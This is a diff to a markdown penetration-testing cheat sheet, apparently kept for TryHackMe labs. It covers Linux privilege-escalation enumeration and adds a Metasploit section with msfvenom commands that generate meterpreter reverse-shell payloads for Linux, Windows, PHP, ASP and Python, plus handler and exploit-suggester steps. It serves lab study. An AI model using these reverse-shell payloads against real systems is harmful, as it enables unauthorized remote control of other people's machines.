@@ -86,7 +86,6 @@ LinPEAS does a lot of the things, that are described in the chapter "Linux" but 
 Inside the THM Attack Box the LinPEAS Script is already downloaded (/root/Desktop/Tools/PEAS/linPEAS) and can be copied to the target machine (refer to [Delivery](#delivery) chapter).  
 Before execution, make sure to adjust the terminal settings (Edit -> Profile Preferences... -> Scrolling -> tick the "Unlimited" box).
 
-
 #### sbit
 Search for executables that have the sbit set, so higher privileges can be achieved during execution.
 
@@ -107,9 +106,53 @@ getcap -r / 2>/dev/null
 find / -writable 2>/dev/null | cut -d "/" -f 2,3 | grep -v proc | sort -u
 ```
 
+
 ### Windows
 
 # Installation
+## Metasploit
+Metasploit can be used for several Vulnerability exploits. Since it fits to every chapter I added it here.  
+
+```bash
+# Create Meterpreter Reverse Shell Payload
+# Linux
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<attackerIP> LPORT=<ListeningPort> -f elf > filename.exe
+
+# Windwos
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<attackerIP> LPORT=<ListeningPort> -f exe > filename.exe
+
+# PHP
+msfvenom -p php/meterpreter_reverse_tcp LHOST=<attackerIP> LPORT=<ListeningPort> -f raw > rev_shell.php
+
+# ASP
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<attackerIP> LPORT=<ListeningPort> -f asp > rev_shell.asp
+
+# Python
+msfvenom -p cmd/unix/reverse_python LHOST=<attackerIP> LPORT=<ListeningPort> -f raw > rev_shell.py
+
+# Catch Reverse Shell
+msfconsole
+use exploit/multi/handler
+# Linux
+set payload linux/x64/meterpreter/reverse_tcp
+# Windows
+set payload windows/meterpreter/reverse_tcp
+
+set LHOST=<attackerIP>
+set LPORT=6666
+
+exploit
+
+# Send Session to background
+bg
+
+# Use Metasploit Exploit suggester to search for vulnerabilites that can be exploited by Metasploit
+use post/multi/recon/local_exploit_suggester
+set SESSION <sessionID>
+exploit
+
+```
+
 # Command & Control
 # Misc
 ## List Creation
